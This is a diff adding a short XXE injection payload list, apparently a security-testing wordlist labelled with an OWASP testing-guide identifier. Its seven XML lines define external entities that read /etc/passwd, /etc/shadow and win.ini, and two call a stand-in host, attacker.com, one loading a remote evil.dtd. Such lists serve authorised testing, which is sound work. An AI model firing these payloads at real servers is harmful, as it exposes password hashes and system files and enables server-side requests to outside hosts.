@@ -1,0 +1,8 @@
+# XML/XXE Injection Payloads - WSTG-INPV-07
+<?xml version="1.0"?><!DOCTYPE test [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><test>&xxe;</test>
+<?xml version="1.0"?><!DOCTYPE test [<!ENTITY xxe SYSTEM "http://attacker.com/">]><test>&xxe;</test>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]><root>&test;</root>
+<?xml version="1.0" encoding="ISO-8859-1"?><!DOCTYPE foo [<!ELEMENT foo ANY><!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>
+<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://attacker.com/evil.dtd"> %xxe;]>
+<?xml version="1.0"?><!DOCTYPE data [<!ENTITY file SYSTEM "file:///etc/shadow">]><data>&file;</data>
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><foo>&xxe;</foo>
